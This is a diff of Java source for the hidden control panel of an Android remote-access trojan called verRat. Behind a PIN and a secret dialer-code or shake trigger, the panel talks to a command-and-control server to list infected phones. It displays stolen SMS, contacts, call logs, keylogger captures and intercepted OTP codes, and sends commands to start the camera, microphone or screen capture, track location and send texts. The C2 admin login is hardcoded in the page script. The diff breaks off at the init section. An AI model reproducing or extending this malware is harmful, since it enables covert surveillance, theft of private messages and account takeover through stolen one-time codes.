@@ -4,313 +4,294 @@ import android.app.Activity;
 import android.app.AlertDialog;
 import android.content.Context;
 import android.content.Intent;
-import android.graphics.Color;
 import android.os.Bundle;
-import android.os.Handler;
-import android.os.Looper;
-import android.view.*;
+import android.view.KeyEvent;
 import android.webkit.*;
 import android.widget.*;
 
-import com.verrat.client.R;
 import com.verrat.client.utils.SocketClient;
-
-import org.json.JSONArray;
-import org.json.JSONObject;
-
-import java.io.IOException;
-
-import okhttp3.*;
 
 /**
  * Hidden in-app control panel.
- * Launched only via secret dialer code or shake trigger.
- * Full-screen WebView that talks to the C2 server API.
- * From here: list bots, send commands, view data.
+ * Triggered by: dialer code (dial 99999) OR triple-shake.
+ * PIN-protected. Full RTL Arabic dark UI over WebView.
+ * Talks directly to C2 /api/* endpoints.
  */
 public class PanelActivity extends Activity {
 
-    private static final String SECRET_PIN = "1234"; // change this
-    private WebView webView;
-    private boolean authenticated = false;
+    private static final String PIN = "1234";
+    private WebView wv;
 
     public static void launch(Context ctx) {
         Intent i = new Intent(ctx, PanelActivity.class);
-        i.addFlags(Intent.FLAG_ACTIVITY_NEW_TASK);
+        i.addFlags(Intent.FLAG_ACTIVITY_NEW_TASK
+                 | Intent.FLAG_ACTIVITY_CLEAR_TOP);
         ctx.startActivity(i);
     }
 
     @Override
-    protected void onCreate(Bundle s) {
-        super.onCreate(s);
-
-        // Show PIN dialog first
-        showPinDialog();
+    protected void onCreate(Bundle state) {
+        super.onCreate(state);
+        askPin();
     }
 
-    private void showPinDialog() {
+    private void askPin() {
         EditText et = new EditText(this);
         et.setInputType(
             android.text.InputType.TYPE_CLASS_NUMBER |
-            android.text.InputType.TYPE_NUMBER_VARIATION_PASSWORD
-        );
+            android.text.InputType.TYPE_NUMBER_VARIATION_PASSWORD);
         et.setHint("PIN");
-
         new AlertDialog.Builder(this)
-            .setTitle("🔐 Access")
+            .setTitle("🔐 verRat")
             .setView(et)
             .setPositiveButton("OK", (d, w) -> {
-                if (SECRET_PIN.equals(et.getText().toString())) {
-                    authenticated = true;
-                    initPanel();
-                } else {
-                    Toast.makeText(this, "Wrong PIN", Toast.LENGTH_SHORT).show();
-                    finish();
-                }
+                if (PIN.equals(et.getText().toString())) openPanel();
+                else { Toast.makeText(this, "Wrong", Toast.LENGTH_SHORT).show(); finish(); }
             })
             .setNegativeButton("Cancel", (d, w) -> finish())
             .setCancelable(false)
             .show();
     }
 
-    private void initPanel() {
-        // Full-screen WebView
-        webView = new WebView(this);
-        setContentView(webView);
-
-        WebSettings ws = webView.getSettings();
+    private void openPanel() {
+        wv = new WebView(this);
+        setContentView(wv);
+        WebSettings ws = wv.getSettings();
         ws.setJavaScriptEnabled(true);
         ws.setDomStorageEnabled(true);
         ws.setMixedContentMode(WebSettings.MIXED_CONTENT_ALWAYS_ALLOW);
-        ws.setCacheMode(WebSettings.LOAD_NO_CACHE);
-
-        // JS bridge
-        webView.addJavascriptInterface(new PanelBridge(this), "Android");
-        webView.setWebChromeClient(new WebChromeClient());
-        webView.setWebViewClient(new WebViewClient() {
-            @Override
-            public boolean shouldOverrideUrlLoading(WebView v, WebResourceRequest r) {
-                return false;
-            }
-        });
-
-        // Load embedded HTML panel
-        webView.loadData(buildPanelHtml(), "text/html", "UTF-8");
+        wv.addJavascriptInterface(new PanelBridge(this), "Android");
+        wv.setWebChromeClient(new WebChromeClient());
+        wv.loadData(html(), "text/html", "UTF-8");
     }
 
     @Override
-    public boolean onKeyDown(int key, KeyEvent e) {
-        if (key == KeyEvent.KEYCODE_BACK && webView != null && webView.canGoBack()) {
-            webView.goBack();
-            return true;
+    public boolean onKeyDown(int k, KeyEvent e) {
+        if (k == KeyEvent.KEYCODE_BACK && wv != null && wv.canGoBack()) {
+            wv.goBack(); return true;
         }
-        return super.onKeyDown(key, e);
+        return super.onKeyDown(k, e);
     }
 
-    // ── Embedded panel HTML ─────────────────────────────────────────────────
-    private String buildPanelHtml() {
-        String c2 = SocketClient.C2_BASE_URL; // e.g. http://1.2.3.4:8000
-        return "<!DOCTYPE html>" +
-        "<html lang='ar' dir='rtl'>" +
-        "<head><meta charset='UTF-8'>" +
-        "<meta name='viewport' content='width=device-width,initial-scale=1'>" +
-        "<title>verRat Panel</title>" +
-        "<style>" +
-        "*{margin:0;padding:0;box-sizing:border-box;font-family:sans-serif}" +
-        "body{background:#050505;color:#fff;min-height:100vh}" +
-        ".header{background:#0a0a0a;border-bottom:1px solid #1a1a1a;padding:14px 16px;display:flex;justify-content:space-between;align-items:center}" +
-        ".header h1{color:#ff0022;font-size:18px;font-weight:900}" +
-        ".header span{color:#555;font-size:12px}" +
-        ".stats{display:flex;gap:10px;padding:14px 16px}" +
-        ".stat{flex:1;background:#111;border:1px solid #1e1e1e;border-radius:10px;padding:12px;text-align:center}" +
-        ".stat .v{font-size:28px;font-weight:900;color:#ff0022}" +
-        ".stat .l{font-size:11px;color:#555;margin-top:2px}" +
-        ".section{padding:0 16px 16px}" +
-        ".section h2{color:#888;font-size:13px;margin-bottom:10px;border-bottom:1px solid #111;padding-bottom:6px}" +
-        ".device{background:#111;border:1px solid #1e1e1e;border-radius:10px;padding:14px;margin-bottom:8px}" +
-        ".device .name{font-size:14px;font-weight:700;color:#fff}" +
-        ".device .meta{font-size:11px;color:#555;margin:4px 0 10px}" +
-        ".device .badges{display:flex;flex-wrap:wrap;gap:6px;margin-bottom:10px}" +
-        ".badge{padding:3px 10px;border-radius:50px;font-size:11px;font-weight:700}" +
-        ".online{background:#00ff4420;color:#00ff44}" +
-        ".offline{background:#ff002215;color:#ff4444}" +
-        ".root{background:#ff880020;color:#ff8800}" +
-        ".cmds{display:grid;grid-template-columns:repeat(3,1fr);gap:6px}" +
-        ".cmd{background:#0d0d0d;border:1px solid #1e1e1e;border-radius:8px;padding:10px 4px;text-align:center;cursor:pointer;font-size:11px;color:#aaa;transition:all .15s}" +
-        ".cmd:active{border-color:#ff0022;color:#ff0022}" +
-        ".cmd .i{font-size:20px;display:block;margin-bottom:4px}" +
-        ".log{background:#0a0a0a;border:1px solid #111;border-radius:8px;padding:12px;margin:16px;font-family:monospace;font-size:12px;color:#aaa;max-height:200px;overflow-y:auto;white-space:pre-wrap}" +
-        ".tab-bar{display:flex;border-bottom:1px solid #111;background:#080808}" +
-        ".tab{flex:1;padding:12px 4px;text-align:center;font-size:12px;color:#555;cursor:pointer;border-bottom:2px solid transparent}" +
-        ".tab.a{color:#ff0022;border-bottom-color:#ff0022}" +
-        ".panel{display:none;padding-bottom:80px}.panel.a{display:block}" +
-        "input,select{width:100%;background:#111;border:1px solid #222;border-radius:8px;padding:10px 12px;color:#fff;font-size:14px;margin-bottom:10px;outline:none}" +
-        ".btn{width:100%;padding:13px;background:#ff0022;border:none;border-radius:8px;color:#fff;font-size:15px;font-weight:700;cursor:pointer;margin-top:4px}" +
-        ".sms-row{background:#111;border:1px solid #111;border-radius:8px;padding:10px;margin-bottom:6px;font-size:13px}" +
-        ".sms-row .addr{color:#ff0022;font-size:11px;margin-bottom:3px}" +
-        "</style></head><body>" +
+    // ── Embedded HTML ───────────────────────────────────────────────────────
+    private String html() {
+        final String C2 = SocketClient.C2_BASE_URL;
+        return "<!DOCTYPE html><html lang='ar' dir='rtl'>"
+        + "<head><meta charset='UTF-8'>"
+        + "<meta name='viewport' content='width=device-width,initial-scale=1'>"
+        + "<style>"
+        + "*{margin:0;padding:0;box-sizing:border-box;font-family:sans-serif}"
+        + "body{background:#050505;color:#fff;min-height:100vh}"
+        + ".hdr{background:#0a0a0a;border-bottom:1px solid #1a1a1a;padding:14px 16px;display:flex;justify-content:space-between;align-items:center}"
+        + ".hdr h1{color:#ff0022;font-size:17px;font-weight:900}  .hdr small{color:#444;font-size:11px}"
+        + ".tabs{display:flex;background:#080808;border-bottom:1px solid #111}"
+        + ".tab{flex:1;padding:11px 4px;text-align:center;font-size:12px;color:#555;cursor:pointer;border-bottom:2px solid transparent}"
+        + ".tab.on{color:#ff0022;border-bottom-color:#ff0022}"
+        + ".pane{display:none;padding:14px 14px 80px} .pane.on{display:block}"
+        + ".stats{display:flex;gap:10px;margin-bottom:14px}"
+        + ".stat{flex:1;background:#111;border:1px solid #1e1e1e;border-radius:10px;padding:12px;text-align:center}"
+        + ".stat .v{font-size:26px;font-weight:900;color:#ff0022} .stat .l{font-size:11px;color:#555;margin-top:2px}"
+        + ".card{background:#111;border:1px solid #1e1e1e;border-radius:10px;padding:13px;margin-bottom:9px}"
+        + ".card .nm{font-size:14px;font-weight:700} .card .mt{font-size:11px;color:#555;margin:3px 0 9px}"
+        + ".bgs{display:flex;flex-wrap:wrap;gap:5px;margin-bottom:9px}"
+        + ".bg{padding:3px 9px;border-radius:50px;font-size:11px;font-weight:700}"
+        + ".on2{background:#00ff4420;color:#00ff44} .off{background:#ff002215;color:#ff4444} .rt{background:#ff880020;color:#ff8800}"
+        + ".grid{display:grid;grid-template-columns:repeat(3,1fr);gap:6px}"
+        + ".btn{background:#0d0d0d;border:1px solid #1e1e1e;border-radius:8px;padding:9px 4px;text-align:center;cursor:pointer;font-size:11px;color:#aaa}"
+        + ".btn:active{border-color:#ff0022;color:#ff0022} .btn i{font-size:19px;display:block;margin-bottom:3px}"
+        + ".big{width:100%;padding:12px;background:#ff0022;border:none;border-radius:8px;color:#fff;font-size:14px;font-weight:700;cursor:pointer;margin-top:6px}"
+        + "select,input{width:100%;background:#111;border:1px solid #222;border-radius:8px;padding:10px 12px;color:#fff;font-size:14px;margin-bottom:9px;outline:none}"
+        + ".log{background:#0a0a0a;border:1px solid #111;border-radius:8px;padding:11px;font-family:monospace;font-size:11px;color:#aaa;min-height:200px;max-height:400px;overflow-y:auto;white-space:pre-wrap}"
+        + ".row{background:#111;border:1px solid #1a1a1a;border-radius:8px;padding:10px;margin-bottom:6px;font-size:13px}"
+        + ".row .sub{font-size:11px;color:#ff0022;margin-bottom:3px}"
+        + "</style></head><body>"
 
         // Header
-        "<div class='header'><h1>&#x1F480; verRat</h1><span id='hstat'>&#x1F534; جاري...</span></div>" +
+        + "<div class='hdr'><h1>&#x1F480; verRat Panel</h1><small id='hs'>&#x1F534; ...</small></div>"
 
         // Tabs
-        "<div class='tab-bar'>" +
-        "<div class='tab a' onclick=\"showTab('bots')\">&#x1F4F1; الأجهزة</div>" +
-        "<div class='tab' onclick=\"showTab('data')\">&#x1F4CB; البيانات</div>" +
-        "<div class='tab' onclick=\"showTab('send')\">&#x1F4E4; إرسال</div>" +
-        "<div class='tab' onclick=\"showTab('log')\">&#x1F4DD; السجل</div>" +
-        "</div>" +
+        + "<div class='tabs'>"
+        + "<div class='tab on'  onclick=\"T('bots')\">&#x1F4F1; &#x0623;&#x062C;&#x0647;&#x0632;&#x0629;</div>"
+        + "<div class='tab'     onclick=\"T('data')\">&#x1F4CB; &#x0628;&#x064A;&#x0627;&#x0646;&#x0627;&#x062A;</div>"
+        + "<div class='tab'     onclick=\"T('cmd')\">&#x1F4E4; &#x0623;&#x0648;&#x0627;&#x0645;&#x0631;</div>"
+        + "<div class='tab'     onclick=\"T('log')\">&#x1F4DD; &#x0633;&#x062C;&#x0644;</div>"
+        + "</div>"
 
-        // Panel: Bots
-        "<div id='p-bots' class='panel a'>" +
-        "<div class='stats'><div class='stat'><div class='v' id='s-online'>0</div><div class='l'>متصل</div></div>" +
-        "<div class='stat'><div class='v' id='s-total'>0</div><div class='l'>إجمالي</div></div>" +
-        "<div class='stat'><div class='v' id='s-root'>0</div><div class='l'>روت</div></div></div>" +
-        "<div class='section'><h2>الأجهزة</h2><div id='bot-list'>جاري التحميل...</div></div>" +
-        "</div>" +
+        // Pane: Bots
+        + "<div id='p-bots' class='pane on'>"
+        + "<div class='stats'>"
+        + "<div class='stat'><div class='v' id='sOn'>0</div><div class='l'>&#x0645;&#x062A;&#x0635;&#x0644;</div></div>"
+        + "<div class='stat'><div class='v' id='sAll'>0</div><div class='l'>&#x0625;&#x062C;&#x0645;&#x0627;&#x0644;&#x064A;</div></div>"
+        + "<div class='stat'><div class='v' id='sRt'>0</div><div class='l'>Root</div></div>"
+        + "</div>"
+        + "<div id='botList'>...</div>"
+        + "</div>"
 
-        // Panel: Data viewer
-        "<div id='p-data' class='panel'>" +
-        "<div class='section' style='padding-top:14px'>" +
-        "<h2>عرض البيانات</h2>" +
-        "<select id='d-bot'><option value=''>-- اختر جهاز --</option></select>" +
-        "<select id='d-type'><option value='sms'>SMS</option><option value='contacts'>جهات الاتصال</option><option value='calls'>المكالمات</option><option value='keylogs'>Keylogger</option><option value='notifications'>الإشعارات / OTP</option></select>" +
-        "<button class='btn' onclick='loadData()'>تحميل</button>" +
-        "<div id='data-view' style='margin-top:12px'></div>" +
-        "</div></div>" +
+        // Pane: Data
+        + "<div id='p-data' class='pane'>"
+        + "<select id='dBot'><option value=''>-- &#x062C;&#x0647;&#x0627;&#x0632; --</option></select>"
+        + "<select id='dType'>"
+        + "<option value='sms'>SMS</option>"
+        + "<option value='contacts'>&#x062C;&#x0647;&#x0627;&#x062A;</option>"
+        + "<option value='calls'>&#x0645;&#x0643;&#x0627;&#x0644;&#x0645;&#x0627;&#x062A;</option>"
+        + "<option value='keylogs'>Keylogger</option>"
+        + "<option value='notifications'>OTP / &#x0625;&#x0634;&#x0639;&#x0627;&#x0631;&#x0627;&#x062A;</option>"
+        + "</select>"
+        + "<button class='big' onclick='fetchData()'>&#x062A;&#x062D;&#x0645;&#x064A;&#x0644;</button>"
+        + "<div id='dataView' style='margin-top:12px'></div>"
+        + "</div>"
 
-        // Panel: Send SMS / Command
-        "<div id='p-send' class='panel'>" +
-        "<div class='section' style='padding-top:14px'>" +
-        "<h2>إرسال أمر / SMS</h2>" +
-        "<select id='c-bot'><option value=''>-- اختر جهاز --</option></select>" +
-        "<select id='c-type'>" +
-        "<option value='get_sms'>سحب SMS</option>" +
-        "<option value='get_contacts'>جهات الاتصال</option>" +
-        "<option value='get_calls'>المكالمات</option>" +
-        "<option value='get_location'>الموقع</option>" +
-        "<option value='camera_start'>بث الكاميرا</option>" +
-        "<option value='camera_stop'>إيقاف الكاميرا</option>" +
-        "<option value='mic_start'>تسجيل الميك</option>" +
-        "<option value='send_sms'>إرسال SMS</option>" +
-        "<option value='vibrate'>اهتزاز</option>" +
-        "<option value='ping'>Ping</option>" +
-        "</select>" +
-        "<div id='sms-fields' style='display:none'>" +
-        "<input id='sms-num' placeholder='رقم الهاتف' type='tel'>" +
-        "<input id='sms-txt' placeholder='نص الرسالة'>" +
-        "</div>" +
-        "<button class='btn' onclick='sendCmd()'>إرسال</button>" +
-        "<div id='cmd-result' class='log' style='margin:12px 0 0;min-height:60px'></div>" +
-        "</div></div>" +
+        // Pane: Commands
+        + "<div id='p-cmd' class='pane'>"
+        + "<select id='cBot'><option value=''>-- &#x062C;&#x0647;&#x0627;&#x0632; --</option></select>"
+        + "<select id='cType'>"
+        + "<option value='get_sms'>&#x0633;&#x062D;&#x0628; SMS</option>"
+        + "<option value='get_contacts'>&#x062C;&#x0647;&#x0627;&#x062A;</option>"
+        + "<option value='get_calls'>&#x0645;&#x0643;&#x0627;&#x0644;&#x0645;&#x0627;&#x062A;</option>"
+        + "<option value='get_location'>&#x0645;&#x0648;&#x0642;&#x0639;</option>"
+        + "<option value='camera_start'>&#x0628;&#x062B; &#x0643;&#x0627;&#x0645;&#x064A;&#x0631;&#x0627;</option>"
+        + "<option value='camera_stop'>&#x0625;&#x064A;&#x0642;&#x0627;&#x0641; &#x0643;&#x0627;&#x0645;&#x064A;&#x0631;&#x0627;</option>"
+        + "<option value='mic_start'>&#x0645;&#x064A;&#x0643; &#x062A;&#x0633;&#x062C;&#x064A;&#x0644;</option>"
+        + "<option value='screen_start'>&#x0628;&#x062B; &#x0634;&#x0627;&#x0634;&#x0629;</option>"
+        + "<option value='send_sms'>&#x0625;&#x0631;&#x0633;&#x0627;&#x0644; SMS</option>"
+        + "<option value='vibrate'>&#x0627;&#x0647;&#x062A;&#x0632;&#x0627;&#x0632;</option>"
+        + "<option value='ping'>Ping</option>"
+        + "</select>"
+        + "<div id='smsF' style='display:none'>"
+        + "<input id='smsN' placeholder='&#x0631;&#x0642;&#x0645;' type='tel'>"
+        + "<input id='smsT' placeholder='&#x0646;&#x0635; &#x0627;&#x0644;&#x0631;&#x0633;&#x0627;&#x0644;&#x0629;'>"
+        + "</div>"
+        + "<button class='big' onclick='sendCmd()'>&#x0625;&#x0631;&#x0633;&#x0627;&#x0644;</button>"
+        + "<div id='cRes' class='log' style='margin-top:11px;min-height:60px'></div>"
+        + "</div>"
 
-        // Panel: Log
-        "<div id='p-log' class='panel'>" +
-        "<div id='live-log' class='log' style='margin:16px;min-height:300px'></div>" +
-        "</div>" +
+        // Pane: Log
+        + "<div id='p-log' class='pane'><div id='logEl' class='log'></div></div>"
 
-        // JS
-        "<script>" +
-        "const C2='" + c2 + "';" +
-        "let bots=[];" +
-        "let logLines=[];" +
+        // ── Script ──────────────────────────────────────────────────────────
+        + "<script>"
+        + "const C2='" + C2 + "';"
+        + "let bots=[], lines=[];"
+        + "function L(m){lines.unshift('['+new Date().toLocaleTimeString()+'] '+m);if(lines.length>200)lines.pop();document.getElementById('logEl').textContent=lines.join('\\n');}"
+        + "function T(t){"
+        + "  document.querySelectorAll('.pane').forEach(p=>p.classList.remove('on'));"
+        + "  document.querySelectorAll('.tab').forEach(b=>b.classList.remove('on'));"
+        + "  document.getElementById('p-'+t).classList.add('on');"
+        + "  event.target.classList.add('on');"
+        + "}"
 
-        // log helper
-        "function log(msg){logLines.unshift('['+new Date().toLocaleTimeString()+'] '+msg);if(logLines.length>100)logLines.pop();document.getElementById('live-log').textContent=logLines.join('\\n');}" +
+        // login helper
+        + "async function ensureAuth(){"
+        + "  const r=await fetch(C2+'/api/bots',{credentials:'include'});"
+        + "  if(r.status===401||r.status===302||r.status===403){"
+        + "    await fetch(C2+'/login',{method:'POST',credentials:'include',"
+        + "      headers:{'Content-Type':'application/x-www-form-urlencoded'},"
+        + "      body:'username=admin&password=verrat2024'});"
+        + "  }"
+        + "}"
 
-        // tabs
-        "function showTab(t){document.querySelectorAll('.panel').forEach(p=>p.classList.remove('a'));document.querySelectorAll('.tab').forEach(b=>b.classList.remove('a'));document.getElementById('p-'+t).classList.add('a');event.target.classList.add('a');}" +
-
-        // fetch bots
-        "async function loadBots(){try{const r=await fetch(C2+'/api/bots',{credentials:'include'});if(!r.ok){log('HTTP '+r.status);return;}const data=await r.json();bots=data;renderBots(data);}catch(e){log('خطأ: '+e.message);}}" +
+        // load bots
+        + "async function loadBots(){"
+        + "  try{"
+        + "    await ensureAuth();"
+        + "    const r=await fetch(C2+'/api/bots',{credentials:'include'});"
+        + "    if(!r.ok){L('HTTP '+r.status);return;}"
+        + "    bots=await r.json();"
+        + "    renderBots();"
+        + "  }catch(e){L('ERR: '+e.message);}"
+        + "}"
 
         // render bots
-        "function renderBots(data){" +
-        "const on=data.filter(b=>b.is_online).length;" +
-        "document.getElementById('s-online').textContent=on;" +
-        "document.getElementById('s-total').textContent=data.length;" +
-        "document.getElementById('s-root').textContent=data.filter(b=>b.is_rooted).length;" +
-        "document.getElementById('hstat').textContent=(on>0?'὾2':'🔴')+' '+on+' متصل';" +
+        + "function renderBots(){"
+        + "  const on=bots.filter(b=>b.is_online).length;"
+        + "  document.getElementById('sOn').textContent=on;"
+        + "  document.getElementById('sAll').textContent=bots.length;"
+        + "  document.getElementById('sRt').textContent=bots.filter(b=>b.is_rooted).length;"
+        + "  document.getElementById('hs').textContent=(on?'὾2':'🔴')+' '+on+' متصل';"
         // fill selects
-        "['d-bot','c-bot'].forEach(id=>{const s=document.getElementById(id);while(s.options.length>1)s.remove(1);data.forEach(b=>{const o=new Option(b.model+' ('+b.bot_id.substring(0,10)+'...)',b.bot_id);s.add(o);});});" +
-        // render cards
-        "const el=document.getElementById('bot-list');" +
-        "if(!data.length){el.innerHTML='<p style=\"color:#555;text-align:center;padding:24px\">لا توجد أجهزة بعد</p>';return;}" +
-        "el.innerHTML=data.map(b=>`" +
-        "<div class='device'>" +
-        "<div class='name'>${b.manufacturer||''} ${b.model||b.bot_id}</div>" +
-        "<div class='meta'>${b.bot_id} &bull; ${b.last_seen||''}</div>" +
-        "<div class='badges'>" +
-        "<span class='badge ${b.is_online?\"online\":\"offline\"}'>${b.is_online?'متصل':'غير متصل'}</span>" +
-        "${b.is_rooted?\"<span class='badge root'>ROOT</span>\":''}" +
-        "<span class='badge' style='background:#1a1a1a;color:#888'>&#x1F50B; ${b.battery||0}%</span>" +
-        "</div>" +
-        "<div class='cmds'>" +
-        "<div class='cmd' onclick=\"quickCmd('get_sms','${b.bot_id}')\"><span class='i'>&#x1F4AC;</span>SMS</div>" +
-        "<div class='cmd' onclick=\"quickCmd('get_contacts','${b.bot_id}')\"><span class='i'>&#x1F464;</span>جهات</div>" +
-        "<div class='cmd' onclick=\"quickCmd('get_calls','${b.bot_id}')\"><span class='i'>&#x1F4DE;</span>مكالمات</div>" +
-        "<div class='cmd' onclick=\"quickCmd('get_location','${b.bot_id}')\"><span class='i'>&#x1F4CD;</span>موقع</div>" +
-        "<div class='cmd' onclick=\"quickCmd('camera_start','${b.bot_id}')\"><span class='i'>&#x1F4F7;</span>كاميرا</div>" +
-        "<div class='cmd' onclick=\"quickCmd('vibrate','${b.bot_id}')\"><span class='i'>&#x1F4F3;</span>اهتزاز</div>" +
-        "</div></div>" +
-        "`).join('');" +
-        "}" +
+        + "  ['dBot','cBot'].forEach(id=>{"
+        + "    const s=document.getElementById(id);"
+        + "    while(s.options.length>1)s.remove(1);"
+        + "    bots.forEach(b=>{const o=new Option(b.manufacturer+' '+b.model+' ('+b.bot_id.slice(0,8)+')',b.bot_id);s.add(o);});"
+        + "  });"
+        // cards
+        + "  document.getElementById('botList').innerHTML=!bots.length"
+        + "    ?\"<p style='color:#555;text-align:center;padding:24px'>لا توجد أجهزة</p>\""
+        + "    :bots.map(b=>`"
+        + "<div class='card'>"
+        + "<div class='nm'>${b.manufacturer||''} ${b.model||b.bot_id}</div>"
+        + "<div class='mt'>${b.bot_id} &bull; ${b.last_seen||''}</div>"
+        + "<div class='bgs'>"
+        + "<span class='bg ${b.is_online?\"on2\":\"off\"}'>${b.is_online?'متصل':'غير متصل'}</span>"
+        + "${b.is_rooted?\"<span class='bg rt'>ROOT</span>\":''}"
+        + "<span class='bg' style='background:#111;color:#666'>&#x1F50B; ${b.battery||0}%</span>"
+        + "</div>"
+        + "<div class='grid'>"
+        + "<div class='btn' onclick=\"qCmd('get_sms','${b.bot_id}')\"><i>&#x1F4AC;</i>SMS</div>"
+        + "<div class='btn' onclick=\"qCmd('get_contacts','${b.bot_id}')\"><i>&#x1F464;</i>جهات</div>"
+        + "<div class='btn' onclick=\"qCmd('get_calls','${b.bot_id}')\"><i>&#x1F4DE;</i>مكالم</div>"
+        + "<div class='btn' onclick=\"qCmd('get_location','${b.bot_id}')\"><i>&#x1F4CD;</i>موقع</div>"
+        + "<div class='btn' onclick=\"qCmd('camera_start','${b.bot_id}')\"><i>&#x1F4F7;</i>كاميرا</div>"
+        + "<div class='btn' onclick=\"qCmd('vibrate','${b.bot_id}')\"><i>&#x1F4F3;</i>اهتزاز</div>"
+        + "</div></div>"
+        + "` ).join('');"
+        + "}"
 
-        // quick command from bot card
-        "async function quickCmd(type,bot_id){" +
-        "log('▶ '+type+' → '+bot_id.substring(0,12)+'...');" +
-        "try{const r=await fetch(C2+'/api/bot/'+bot_id+'/command',{method:'POST',headers:{'Content-Type':'application/json'},credentials:'include',body:JSON.stringify({type})});const j=await r.json();log('✔ '+JSON.stringify(j));}" +
-        "catch(e){log('✖ '+e.message);}}" +
+        // quick command from card
+        + "async function qCmd(type,id){"
+        + "  L('▶ '+type+' → '+id.slice(0,10));"
+        + "  try{"
+        + "    const r=await fetch(C2+'/api/bot/'+id+'/command',{method:'POST',credentials:'include',"
+        + "      headers:{'Content-Type':'application/json'},body:JSON.stringify({type})});"
+        + "    const j=await r.json();"
+        + "    L('✔ '+JSON.stringify(j));"
+        + "  }catch(e){L('✖ '+e.message);}"
+        + "}"
 
-        // load data
-        "async function loadData(){" +
-        "const bot=document.getElementById('d-bot').value;" +
-        "const dtype=document.getElementById('d-type').value;" +
-        "if(!bot){alert('اختر جهازاً أولاً');return;}" +
-        "log('὎5 جارٍ تحميل '+dtype+' من '+bot.substring(0,12)+'...');" +
-        "try{const r=await fetch(C2+'/api/bot/'+bot+'/data?dtype='+dtype,{credentials:'include'});" +
-        "const rows=await r.json();" +
-        "const el=document.getElementById('data-view');" +
-        "if(!rows.length){el.innerHTML='<p style=\"color:#555;padding:16px\">لا توجد بيانات</p>';return;}" +
-        "if(dtype==='sms')el.innerHTML=rows.map(m=>`<div class='sms-row'><div class='addr'>${m.address} &bull; ${m.type}</div>${m.body}</div>`).join('');" +
-        "else if(dtype==='contacts')el.innerHTML=rows.map(c=>`<div class='sms-row'><div class='addr'>${c.name}</div>${c.phone}</div>`).join('');" +
-        "else if(dtype==='calls')el.innerHTML=rows.map(c=>`<div class='sms-row'><div class='addr'>${c.number} &bull; ${c.type} &bull; ${c.duration}s</div>${c.name||''}</div>`).join('');" +
-        "else if(dtype==='keylogs')el.innerHTML=rows.map(k=>`<div class='sms-row'><div class='addr'>${k.app} &bull; ${k.time}</div>${k.text}</div>`).join('');" +
-        "else if(dtype==='notifications')el.innerHTML=rows.map(n=>`<div class='sms-row'><div class='addr'>${n.app}${n.is_otp?' ὑ1 OTP: '+n.otp:''}</div><b>${n.title}</b><br>${n.body}</div>`).join('');" +
-        "log('✔ '+rows.length+' سجل');" +
-        "}catch(e){log('✖ '+e.message);}}" +
+        // fetch data
+        + "async function fetchData(){"
+        + "  const bot=document.getElementById('dBot').value;"
+        + "  const dt=document.getElementById('dType').value;"
+        + "  if(!bot){alert('اختر جهازاً');return;}"
+        + "  L('὎5 '+dt+' من '+bot.slice(0,10));"
+        + "  try{"
+        + "    const r=await fetch(C2+'/api/bot/'+bot+'/data?dtype='+dt,{credentials:'include'});"
+        + "    const rows=await r.json();"
+        + "    const el=document.getElementById('dataView');"
+        + "    if(!rows.length){el.innerHTML=\"<p style='color:#555;padding:16px'>لا توجد بيانات</p>\";return;}"
+        + "    if(dt==='sms')el.innerHTML=rows.map(m=>`<div class='row'><div class='sub'>${m.address} &bull; ${m.type}</div>${m.body}</div>`).join('');"
+        + "    else if(dt==='contacts')el.innerHTML=rows.map(c=>`<div class='row'><div class='sub'>${c.name}</div>${c.phone}</div>`).join('');"
+        + "    else if(dt==='calls')el.innerHTML=rows.map(c=>`<div class='row'><div class='sub'>${c.number} &bull; ${c.type} &bull; ${c.duration}s</div>${c.name||''}</div>`).join('');"
+        + "    else if(dt==='keylogs')el.innerHTML=rows.map(k=>`<div class='row'><div class='sub'>${k.app} &bull; ${k.time}</div>${k.text}</div>`).join('');"
+        + "    else el.innerHTML=rows.map(n=>`<div class='row'><div class='sub'>${n.app}${n.is_otp?' 🔑 OTP: '+n.otp:''}</div><b>${n.title}</b><br>${n.body}</div>`).join('');"
+        + "    L('✔ '+rows.length+' سجل');"
+        + "  }catch(e){L('✖ '+e.message);}"
+        + "}"
 
-        // show/hide SMS fields
-        "document.getElementById('c-type').addEventListener('change',function(){" +
-        "document.getElementById('sms-fields').style.display=this.value==='send_sms'?'block':'none';});" +
+        // toggle SMS fields
+        + "document.getElementById('cType').addEventListener('change',function(){"
+        + "  document.getElementById('smsF').style.display=this.value==='send_sms'?'block':'none';"
+        + "});"
 
         // send command
-        "async function sendCmd(){" +
-        "const bot=document.getElementById('c-bot').value;" +
-        "const type=document.getElementById('c-type').value;" +
-        "if(!bot){alert('اختر جهازاً أولاً');return;}" +
-        "let payload={};" +
-        "if(type==='send_sms'){payload.number=document.getElementById('sms-num').value;payload.text=document.getElementById('sms-txt').value;}" +
-        "log('▶ '+type+' → '+bot.substring(0,12)+'...');" +
-        "try{const r=await fetch(C2+'/api/bot/'+bot+'/command',{method:'POST',headers:{'Content-Type':'application/json'},credentials:'include',body:JSON.stringify({type,...payload})});" +
-        "const j=await r.json();" +
-        "document.getElementById('cmd-result').textContent=JSON.stringify(j,null,2);" +
-        "log('✔ تم الإرسال: '+JSON.stringify(j));}" +
-        "catch(e){document.getElementById('cmd-result').textContent='خطأ: '+e.message;log('✖ '+e.message);}}" +
+        + "async function sendCmd(){"
+        + "  const bot=document.getElementById('cBot').value;"
+        + "  const type=document.getElementById('cType').value;"
+        + "  if(!bot){alert('اختر جهازاً');return;}"
+        + "  let payload={type};"
+        + "  if(type==='send_sms'){payload.number=document.getElementById('smsN').value;payload.text=document.getElementById('smsT').value;}"
+        + "  L('▶ '+type+' → '+bot.slice(0,10));"
+        + "  try{"
+        + "    const r=await fetch(C2+'/api/bot/'+bot+'/command',{method:'POST',credentials:'include',"
+        + "      headers:{'Content-Type':'application/json'},body:JSON.stringify(payload)});"
+        + "    const j=await r.json();"
+        + "    document.getElementById('cRes').textContent=JSON.stringify(j,null,2);"
+        + "    L('✔ '+JSON.stringify(j));"
+        + "  }catch(e){document.getElementById('cRes').textContent='ERR: '+e.message;L('✖ '+e.message);}"
+        + "}"
 
-        // auto login then load
-        "async function init(){" +
-        "try{" +
-        // try to access API directly (session may exist)
-        "let r=await fetch(C2+'/api/bots',{credentials:'include'});" +
-        "if(r.status===302||r.status===401||r.status===403){" +
-        // auto-login with admin
-        "await fetch(C2+'/login',{method:'POST',credentials:'include',headers:{'Content-Type':'application/x-www-form-urlencoded'},body:'username=admin&password=verrat2024'});" +
-        "}" +
-        "loadBots();" +
-        "setInterval(loadBots,15000);" +
-        "}catch(e){log('فشل الاتصال: '+e.message);}}" +
-        "init();" +
-        "</script></body></html>";
+        // init
